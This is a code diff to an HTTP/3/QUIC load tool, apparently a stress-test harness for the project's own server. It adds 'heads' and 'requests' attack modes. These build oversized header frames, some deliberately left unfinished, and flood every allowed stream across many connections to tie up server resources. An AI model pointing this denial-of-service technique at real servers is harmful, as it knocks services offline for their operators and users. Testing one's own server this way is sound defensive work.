@@ -23,9 +23,14 @@ TURN :: time.Millisecond
 QUIET :: 100 * time.Millisecond
 STATUS :: time.Second
 
+HEAD_MOST :: 16 << 10
+HEAD_FIELD :: 1 << 10
+
 Mode :: enum {
 	Blocks,
 	Streams,
+	Heads,
+	Requests,
 }
 
 Options :: struct {
@@ -37,6 +42,7 @@ Options :: struct {
 	hold:    time.Duration,
 	ping:    time.Duration,
 	earn:    int,
+	head:    int,
 }
 
 Phase :: enum {
@@ -70,6 +76,7 @@ Run :: struct {
 	opened:    int,
 	began:     time.Tick,
 	max_data:  u64,
+	head:      []u8,
 }
 
 options_parse :: proc() -> Options {
@@ -81,6 +88,7 @@ options_parse :: proc() -> Options {
 		ramp    = time.Second,
 		hold    = 60 * time.Second,
 		ping    = 10 * time.Second,
+		head    = 100,
 	}
 
 	for arg in os.args[1:] {
@@ -102,12 +110,18 @@ options_parse :: proc() -> Options {
 			o.ping = time.Duration(number) * time.Second
 		case "earn":
 			o.earn = int(min(number, EARN_MOST))
+		case "head":
+			o.head = int(clamp(number, 0, HEAD_MOST))
 		case "mode":
 			switch value {
 			case "blocks":
 				o.mode = .Blocks
 			case "streams":
 				o.mode = .Streams
+			case "heads":
+				o.mode = .Heads
+			case "requests":
+				o.mode = .Requests
 			case:
 				fmt.eprintln("unknown mode", value)
 				os.exit(2)
@@ -118,10 +132,10 @@ options_parse :: proc() -> Options {
 		}
 	}
 
-	positive := o.port > 0 && o.streams > 0 && o.conns > 0 && o.ping > 0
+	positive := o.port > 0 && o.streams > 0 && o.conns > 0 && o.ping > 0 && o.head > 0
 
 	if !positive || o.ramp < 0 || o.hold < 0 || o.earn < 0 {
-		fmt.eprintln("port, streams, conns and ping are positive; ramp, hold and earn are not negative")
+		fmt.eprintln("port, streams, conns, ping and head are positive; ramp, hold and earn are not negative")
 		os.exit(2)
 	}
 
@@ -204,6 +218,8 @@ attacker_plan :: proc(run: ^Run, a: ^Attacker) -> (more: bool) {
 		a.hold = raw.hold_blocks(streams, window, credit)
 	case .Streams:
 		a.hold = raw.hold_streams(streams)
+	case .Heads, .Requests:
+		return true
 	}
 
 	a.hold.from = a.streams
@@ -251,6 +267,57 @@ attacker_earned :: proc(a: ^Attacker) -> bool {
 	sent := quic.find_buf(transport, 0)
 
 	return sent == nil || sent.n == 0
+}
+
+attacker_heads :: proc(run: ^Run, a: ^Attacker) -> (done: bool) {
+	transport := &a.client.transport
+	allowed := min(u64(run.options.streams), transport.peer_bidi_streams)
+
+	for {
+		if a.owed == 0 && u64(a.streams) >= allowed {
+			return true
+		}
+
+		if a.owed == 0 {
+			a.streams += 1
+			a.owed = len(run.head)
+			a.client.next_bidi = u64(a.streams) << 2
+		}
+
+		rest := run.head[len(run.head) - a.owed:]
+		part := rest[:min(len(rest), quic.CONNECTION_STREAM_BYTES)]
+		n, failed := quic.write(transport, u64(a.streams - 1) << 2, part, false)
+
+		if failed != .None || n == 0 {
+			return false
+		}
+
+		a.owed -= n
+	}
+}
+
+head_build :: proc(options: Options) -> []u8 {
+	section := make([dynamic]u8)
+	append(&section, 0, 0, 0xd4, 0xd7, 0x51, 3, '/', 'u', 'p', 0x50, len(NAME))
+	append(&section, NAME)
+
+	for len(section) < options.head {
+		value := min(options.head - len(section), HEAD_FIELD)
+		append(&section, 0x21, 'x', 0x7f, u8(value & 0x7f) | 0x80, u8(value >> 7))
+
+		for _ in 0 ..< value + 0x7f {
+			append(&section, 'a')
+		}
+	}
+
+	size := transmute([4]u8)(u32be(len(section)) | 0x80000000)
+	frame := make([dynamic]u8)
+	append(&frame, 1)
+	append(&frame, ..size[:])
+	append(&frame, ..section[:])
+	delete(section)
+
+	return frame[:len(frame) - int(options.mode == .Heads)]
 }
 
 attacker_ready :: proc(c: ^http3.Client) -> bool {
@@ -322,7 +389,12 @@ attacker_step :: proc(run: ^Run, index: int, now: time.Tick) {
 			a.phase = .Filling if attacker_plan(run, a) else .Holding
 		}
 	case .Filling:
-		attacker_fill(run, index, now)
+		if len(run.head) == 0 {
+			attacker_fill(run, index, now)
+		} else if attacker_heads(run, a) {
+			a.phase = .Holding
+			a.ping_at = time.tick_add(now, run.options.ping)
+		}
 	case .Holding:
 		if attacker_plan(run, a) {
 			a.phase = .Filling
@@ -417,11 +489,16 @@ main :: proc() {
 	added, roots_error := async.cert_pool_parse(&run.roots, CERT)
 
 	assert(added && roots_error == nil)
+
+	if run.options.mode == .Heads || run.options.mode == .Requests {
+		run.head = head_build(run.options)
+	}
+
 	run.attackers = make([]Attacker, run.options.conns)
 	run.fds = make([]posix.pollfd, run.options.conns)
 	run.began = time.tick_now()
 	fmt.printf(
-		"begin port=%d mode=%v streams=%d conns=%d ramp=%v hold=%v ping=%v earn=%d\n",
+		"begin port=%d mode=%v streams=%d conns=%d ramp=%v hold=%v ping=%v earn=%d head=%d\n",
 		run.options.port,
 		run.options.mode,
 		run.options.streams,
@@ -430,6 +507,7 @@ main :: proc() {
 		run.options.hold,
 		run.options.ping,
 		run.options.earn,
+		run.options.head,
 	)
 	os.flush(os.stdout)
 	reported := run.began
